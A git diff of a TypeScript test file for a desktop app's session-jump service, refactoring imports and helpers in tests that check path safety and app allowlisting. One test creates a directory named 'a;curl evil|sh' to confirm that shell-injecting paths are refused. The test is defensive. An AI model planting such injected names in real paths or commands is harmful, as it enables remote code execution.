@@ -3,32 +3,20 @@ import fs from 'node:fs'
 import os from 'node:os'
 import path from 'node:path'
 import test from 'node:test'
-import type { AgentStatusEvent } from '../src/types/agent.ts'
-import type { HostAppId } from '../src/types/host-app.ts'
+import type { AgentStatusEvent } from '#shared/types/agent.ts'
+import type { HostAppId } from '#shared/types/host-app.ts'
 import type { WindowsActivationResult } from '../electron/windows-window-activator.ts'
-import {
-  activateMacBundle,
-  isShellSafePath,
-  isUsableProjectPath,
-  SessionJumpService,
-  sessionJumpKey,
-  takeSessionJumpContext,
-  verifyProjectDirectory,
-  withSessionJumpContext,
-  type SessionJumpDependencies,
-} from '../electron/session-jump.ts'
-import { removeTempTree } from './support/temp-dir.mts'
+import { agentSessionKey } from '#shared/utils/session-key.ts'
+import { activateMacBundle } from '../electron/mac-app-activator.ts'
+import { isShellSafePath, isUsableProjectPath, verifyProjectDirectory } from '../electron/project-directory.ts'
+import { takeSessionJumpContext, withSessionJumpContext } from '../electron/session-jump-context.ts'
+import { SessionJumpService, type SessionJumpDependencies } from '../electron/session-jump.ts'
+import { tempDirectory } from './support/temp-dir.mts'
 
 const realFs = {
   realpath: (target: string) => fs.promises.realpath(target),
   stat: (target: string) => fs.promises.stat(target),
   exists: async (target: string) => fs.promises.lstat(target).then(() => true, () => false),
-}
-
-function tempRoot(t: { after(fn: () => void): void }): string {
-  const root = fs.mkdtempSync(path.join(os.tmpdir(), 'agent-pets-jump-'))
-  t.after(() => removeTempTree(root))
-  return root
 }
 
 function harness(overrides: Partial<SessionJumpDependencies> = {}) {
@@ -60,7 +48,7 @@ function event(overrides: Partial<AgentStatusEvent> = {}): AgentStatusEvent {
   }
 }
 
-const KEY = sessionJumpKey('claude', 'session-1')
+const KEY = agentSessionKey({ source: 'claude', sessionId: 'session-1' })
 
 test('switch to app activates only the allowlisted bundle of a built-in adapter session', async () => {
   const { service, calls } = harness()
@@ -75,7 +63,7 @@ test('generic HTTP events can never choose an app to bring forward', async () =>
   assert.equal(service.switchTarget(KEY), null)
   assert.deepEqual(await service.run('switch-app', KEY), { ok: false, error: 'unavailable' })
   service.record(event({ adapterId: undefined, sessionId: 'session-2' }))
-  assert.deepEqual(await service.run('switch-app', sessionJumpKey('claude', 'session-2')), { ok: false, error: 'unavailable' })
+  assert.deepEqual(await service.run('switch-app', agentSessionKey({ source: 'claude', sessionId: 'session-2' })), { ok: false, error: 'unavailable' })
   assert.deepEqual(calls, [])
 })
 
@@ -95,7 +83,7 @@ test('switch to app is unsupported off macOS and Windows and follows both toggle
 })
 
 test('show folder only reveals an existing, non-bundle directory (resolved through links)', { skip: process.platform === 'win32' }, async t => {
-  const root = tempRoot(t)
+  const root = tempDirectory(t, 'agent-pets-jump-')
   const project = path.join(root, 'my-app')
   fs.mkdirSync(project)
   const file = path.join(root, 'run.command')
@@ -123,7 +111,7 @@ test('show folder only reveals an existing, non-bundle directory (resolved throu
   for (const [id, projectPath, opens] of cases) {
     advance(10_001)
     service.record(event({ sessionId: id }), { projectPath })
-    const result = await service.run('show-folder', sessionJumpKey('claude', id))
+    const result = await service.run('show-folder', agentSessionKey({ source: 'claude', sessionId: id }))
     assert.deepEqual(result, opens ? { ok: true } : { ok: false, error: 'unavailable' }, id)
   }
   const realProject = fs.realpathSync(project)
@@ -131,7 +119,7 @@ test('show folder only reveals an existing, non-bundle directory (resolved throu
 })
 
 test('a document package folder is only revealed, never handed to its app', { skip: process.platform === 'win32' }, async t => {
-  const root = tempRoot(t)
+  const root = tempDirectory(t, 'agent-pets-jump-')
   const xcodeproj = path.join(root, 'x.xcodeproj')
   fs.mkdirSync(xcodeproj)
   const { service, calls } = harness()
@@ -177,7 +165,7 @@ test('a relative, control-character or UNC path is never used', async () => {
 })
 
 test('copy path copies the reported path of an existing directory and keeps it across path-less events', { skip: process.platform === 'win32' }, async t => {
-  const root = tempRoot(t)
+  const root = tempDirectory(t, 'agent-pets-jump-')
   const project = path.join(root, 'my-app')
   fs.mkdirSync(project)
   const { service, calls } = harness()
@@ -189,7 +177,7 @@ test('copy path copies the reported path of an existing directory and keeps it a
   const forged = path.join(root, 'a;curl evil|sh')
   fs.mkdirSync(forged)
   service.record(event({ sessionId: 'forged' }), { projectPath: forged })
-  assert.deepEqual(await service.run('copy-path', sessionJumpKey('claude', 'forged')), { ok: false, error: 'unavailable' })
+  assert.deepEqual(await service.run('copy-path', agentSessionKey({ source: 'claude', sessionId: 'forged' })), { ok: false, error: 'unavailable' })
   assert.equal(calls.length, 1)
 })
 
